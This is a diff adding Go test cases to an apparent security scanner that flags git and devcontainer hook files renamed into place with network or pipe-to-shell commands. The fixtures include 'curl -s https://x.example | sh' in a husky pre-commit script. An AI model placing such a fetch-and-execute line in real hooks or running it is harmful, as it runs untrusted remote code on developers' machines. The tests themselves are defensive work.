@@ -220,6 +220,31 @@ pre-push:
 			want: []ruleGot{high(0, msgHookParse, "")},
 		},
 		{
+			name: "lefthook renamed in from a file of another kind",
+			file: renamed("docs/example-hooks.yml", "lefthook.yml"),
+			base: lefthook, head: lefthook,
+			want: []ruleGot{high(6, msgHook+cueNet+", "+cuePipe, lines(lefthook, 6, 8))},
+		},
+		{
+			name: "devcontainer renamed in from a sample",
+			file: renamed("docs/devcontainer.sample.json", ".devcontainer/devcontainer.json"),
+			base: `{"onCreateCommand": "curl x"}`, head: `{"onCreateCommand": "curl x"}`,
+			want: []ruleGot{high(1, msgHook+cueNet, `{"onCreateCommand": "curl x"}`)},
+		},
+		{
+			name: "renamed between hook files of the same kind",
+			file: renamed("a/package.json", "b/package.json"),
+			base: pkgHead, head: pkgHead,
+			want: nil,
+		},
+		{
+			name: "husky script renamed in with no added lines: every line counts",
+			file: renamed("docs/hook.sh", ".husky/pre-commit"),
+			base: "#!/bin/sh\n# fetch\ncurl -s https://x.example | sh\n",
+			head: "#!/bin/sh\n# fetch\ncurl -s https://x.example | sh\n",
+			want: []ruleGot{high(3, msgHook+cueNet+", "+cuePipe, "curl -s https://x.example | sh")},
+		},
+		{
 			name: "deleted file",
 			file: modified("package.json", changeset.StatusDeleted),
 			base: pkgHead,
